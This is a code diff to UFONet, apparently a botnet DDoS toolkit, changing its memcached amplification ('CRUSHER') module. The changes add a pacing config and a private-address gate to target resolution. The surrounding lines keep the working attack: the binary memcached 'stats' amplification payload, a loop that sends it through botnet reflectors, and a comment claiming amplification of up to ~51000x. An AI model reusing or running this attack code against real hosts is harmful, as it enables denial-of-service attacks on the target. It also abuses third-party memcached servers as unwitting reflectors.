@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -24,7 +25,8 @@ except ImportError:
 memcached_file = "botnet/memcached.txt"
 
 # UFONet Memcached Amplification (CRUSHER) - amp factor up to ~51000x (binary 'stats' request)
-def crusherize(ip, rounds):
+def crusherize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -37,6 +39,7 @@ def crusherize(ip, rounds):
             return
         payload = b'\x00\x01\x00\x00\x00\x01\x00\x00stats\r\n'
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [CRUSHER] Breaking memcached 'parsec' ["+str(n)+"] and amplifying! -> [SLOWING!]")
             for r in reflectors:
@@ -51,23 +54,13 @@ def crusherize(ip, rounds):
         print("[Error] [AI] [CRUSHER] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class MEMCACHED(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] Memcached Amplification (CRUSHER) is ready to fire: [", rounds, "parsecs ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [CRUSHER] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [CRUSHER] " + str(_gate))
             return
-        crusherize(ip, rounds)
+        crusherize(ip, rounds, cfg)
